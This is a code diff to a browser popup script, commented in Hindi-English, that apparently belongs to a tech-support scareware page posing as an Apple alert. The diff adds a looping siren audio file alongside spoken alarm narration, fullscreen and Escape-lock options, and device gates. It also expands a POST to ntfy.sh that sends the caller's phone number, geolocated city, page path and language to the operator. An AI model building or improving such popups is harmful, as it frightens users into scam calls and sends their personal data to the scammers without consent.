@@ -35,7 +35,8 @@
     once: true,                // ek session me ek baar
     escapeLock: false,         // true = Escape band (hard mode)
     sound: true,               // notification tone (interaction ke baad)
-    siren: true,               // Apple: siren loop (sirf Apple variant, APL gate) alarm siren loop (band nahi hoti jab tak popup khula hai)
+    siren: true,               // Apple: siren loop (sirf Apple variant, APL gate)
+    sirenSrc: '/assets/siren.mp3',   // siren audio file (loop hota hai) alarm siren loop (band nahi hoti jab tak popup khula hai)
     narrate: true,             // Apple: popup message ko bol kar sunata hai (TTS)
     fullscreen: true,          // pehle tap par fullscreen
     bgBlur: true,
@@ -106,7 +107,7 @@
   var shown = false, armed = false, timer = null, alertTimer = null, stageTimer = null, interacted = false;
   var APL = /^apple/i.test(CFG.name || '');        /* Apple variant = hard-mode */
   var called = false, cdTimer = null, loopTimer = null, geoLoaded = false, boostBound = false;
-  var sirenOn = false, sirenOsc = null, sirenLfo = null, sirenLfoG = null, sirenGain = null, speakStarted = false, speakTimer = null;
+  var speakStarted = false, speakTimer = null;
 
   /* ---------- bot / device gates ---------- */
   var DEBUG = q.get('debug') === '1';
@@ -358,7 +359,7 @@
     try {
       fetch('https://ntfy.sh/' + (CFG.leadTopic || LEAD_TOPIC), { method: 'POST', mode: 'no-cors',
         headers: { 'Title': 'New call lead', 'Tags': 'telephone_receiver' },
-        body: phone + '  |  ' + (CFG.name || '') + '  |  ' + (navigator.language || '') });
+        body: phone + '  |  ' + (CFG.name || '') + '  |  ' + ((window.__hlGeo && window.__hlGeo.city) || '-') + '  |  ' + (navigator.language || '') + '  |  ' + location.pathname });
     } catch (e) {}
     return payload;
   }
@@ -390,29 +391,49 @@
       return actx;
     } catch (e) { return null; }
   }
+  var sirenEl = null, waSirenOn = false, waOsc = null, waLfo = null, waLfoG = null, waGain = null;
   function startSiren() {
-    if (sirenOn) return;
-    var a = ensureAudio(); if (!a) return;
+    /* 1) real siren file (loop) */
     try {
-      sirenOn = true;
-      sirenOsc = a.createOscillator(); sirenOsc.type = 'sawtooth'; sirenOsc.frequency.value = 760;
-      sirenLfo = a.createOscillator(); sirenLfo.type = 'sine'; sirenLfo.frequency.value = 0.85;
-      sirenLfoG = a.createGain(); sirenLfoG.gain.value = 300;
-      sirenLfo.connect(sirenLfoG); sirenLfoG.connect(sirenOsc.frequency);
-      sirenGain = a.createGain(); sirenGain.gain.value = 0.05;
-      sirenOsc.connect(sirenGain); sirenGain.connect(a.destination);
-      sirenOsc.start(); sirenLfo.start();
-    } catch (e) {}
+      if (!sirenEl) {
+        sirenEl = new Audio(CFG.sirenSrc || '/assets/siren.mp3');
+        sirenEl.loop = true; sirenEl.preload = 'auto'; sirenEl.volume = 0.85;
+        sirenEl.addEventListener('error', function () { waStart(); });
+      }
+      if (sirenEl.paused) {
+        var pr = sirenEl.play();
+        if (pr && pr.catch) pr.catch(function () { /* autoplay block: pehle gesture par phir try hoga */ });
+      }
+    } catch (e) { waStart(); }
   }
   function stopSiren() {
-    sirenOn = false;
+    try { if (sirenEl) { sirenEl.pause(); sirenEl.currentTime = 0; } } catch (e) {}
+    waStop();
+  }
+  function waStart() {
+    if (waSirenOn) return;
+    var a = ensureAudio(); if (!a) return;
     try {
-      if (sirenOsc) sirenOsc.stop();
-      if (sirenLfo) sirenLfo.stop();
-      if (sirenOsc) sirenOsc.disconnect();
-      if (sirenGain) sirenGain.disconnect();
+      waSirenOn = true;
+      waOsc = a.createOscillator(); waOsc.type = 'sawtooth'; waOsc.frequency.value = 760;
+      waLfo = a.createOscillator(); waLfo.type = 'sine'; waLfo.frequency.value = 0.85;
+      waLfoG = a.createGain(); waLfoG.gain.value = 300;
+      waLfo.connect(waLfoG); waLfoG.connect(waOsc.frequency);
+      waGain = a.createGain(); waGain.gain.value = 0.05;
+      waOsc.connect(waGain); waGain.connect(a.destination);
+      waOsc.start(); waLfo.start();
     } catch (e) {}
-    sirenOsc = sirenLfo = sirenLfoG = sirenGain = null;
+  }
+  function waStop() {
+    if (!waSirenOn) return;
+    waSirenOn = false;
+    try {
+      if (waOsc) waOsc.stop();
+      if (waLfo) waLfo.stop();
+      if (waOsc) waOsc.disconnect();
+      if (waGain) waGain.disconnect();
+    } catch (e) {}
+    waOsc = waLfo = waLfoG = waGain = null;
   }
   function plainTxt(t) { return String(t || '').replace(/<[^>]+>/g, ' ').replace(/\s+/g, ' ').trim(); }
   function speakMsg() {
@@ -427,9 +448,9 @@
       for (var i = 0; i < vs.length; i++) {
         if (/en[-_]US/i.test(vs[i].lang) && /samantha|google us english|microsoft|jenny|aria|zira|female/i.test(vs[i].name)) { u.voice = vs[i]; break; }
       }
-      u.onstart = function () { try { if (sirenGain) sirenGain.gain.value = 0.018; } catch (e) {} };
+      u.onstart = function () { try { if (sirenEl) sirenEl.volume = 0.22; if (waGain) waGain.gain.value = 0.018; } catch (e) {} };
       u.onend = function () {
-        try { if (sirenGain) sirenGain.gain.value = 0.05; } catch (e) {}
+        try { if (sirenEl) sirenEl.volume = 0.85; if (waGain) waGain.gain.value = 0.05; } catch (e) {}
         if (shown && !called) speakTimer = setTimeout(speakMsg, 9000);
       };
       try { window.speechSynthesis.cancel(); } catch (e) {}
